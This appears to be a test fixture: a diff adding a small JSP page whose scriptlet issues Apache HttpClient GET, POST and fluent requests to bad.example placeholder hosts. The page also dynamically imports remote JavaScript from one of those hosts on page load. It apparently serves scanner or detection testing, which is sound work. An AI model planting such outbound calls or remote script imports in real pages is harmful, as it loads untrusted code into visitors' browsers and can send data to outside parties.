@@ -1,0 +1,12 @@
+<!DOCTYPE html>
+<html><body>
+<%
+// Sanitized Java IR: Apache HttpClient / URI / fluent leftovers
+org.apache.http.client.methods.HttpGet g = new HttpGet("https://jsp-httpget.bad.example/g");
+HttpPost p = new HttpPost("https://jsp-httppost.bad.example/p");
+Request.Get("https://jsp-fluent.bad.example/f").execute();
+java.net.URI u = URI.create("https://jsp-uri.bad.example/u");
+builder.uri(URI.create("https://jsp-builder.bad.example/b"));
+%>
+<script>import("https://jsp-hc-import.bad.example/i.js");</script>
+</body></html>
